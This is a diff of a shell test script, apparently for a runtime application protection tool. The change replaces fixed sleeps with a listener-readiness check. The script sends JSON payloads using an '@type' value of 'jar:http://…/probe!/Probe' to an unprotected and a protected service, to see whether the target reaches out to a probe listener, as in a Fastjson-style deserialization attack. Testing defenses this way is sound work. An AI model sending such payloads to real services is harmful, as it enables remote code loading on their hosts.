@@ -87,6 +87,7 @@ except Exception as exc:
 finally:
     sock.close()
 PY
+  ohmyrasp_listening "$port"
 }
 
 decimal_ipv4() {
@@ -180,7 +181,6 @@ dec_ip="$(decimal_ipv4 "$gateway_ip")"
 baseline_listener="${baseline_dir}/jar-http-listener.txt"
 start_http_probe_listener "$baseline_listener_port" "$baseline_listener" 15
 baseline_listener_pid=$!
-sleep 0.5
 stage1_baseline_payload="{\"@type\":\"jar:http://${dec_ip}:${baseline_listener_port}/probe!/Probe\"}"
 send_json "$baseline_port" "$stage1_baseline_payload" "${baseline_dir}/stage1.response" >/dev/null
 wait "$baseline_listener_pid"
@@ -194,7 +194,6 @@ fi
 protected_listener="${protected_dir}/jar-http-listener.txt"
 start_http_probe_listener "$protected_listener_port" "$protected_listener" 6
 protected_listener_pid=$!
-sleep 0.5
 stage1_protected_payload="{\"@type\":\"jar:http://${dec_ip}:${protected_listener_port}/probe!/Probe\"}"
 stage1_protected_status="$(send_json "$protected_port" "$stage1_protected_payload" "${protected_dir}/stage1.response")"
 wait "$protected_listener_pid"
